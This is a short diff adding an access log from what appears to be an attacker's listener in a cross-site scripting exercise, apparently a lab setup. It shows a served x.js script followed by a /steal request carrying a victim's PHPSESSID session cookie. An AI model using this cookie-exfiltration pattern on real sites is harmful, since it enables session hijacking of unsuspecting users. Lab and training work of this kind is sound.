@@ -1,0 +1,5 @@
+127.0.0.1 - - [09/Dec/2026 01:27:41] "GET / HTTP/1.1" 200 -
+127.0.0.1 - - [09/Dec/2026 01:27:48] "GET /x.js HTTP/1.1" 200 -
+192.168.90.1 - - [09/Dec/2026 01:28:16] "GET /x.js HTTP/1.1" 200 -
+192.168.90.1 - - [09/Dec/2026 01:28:16] code 404, message File not found
+192.168.90.1 - - [09/Dec/2026 01:28:16] "GET /steal?cookie=PHPSESSID%3Dg106a0j85jtja06qgqcmk9l2n0%3B%20security%3Dlow HTTP/1.1" 404 -
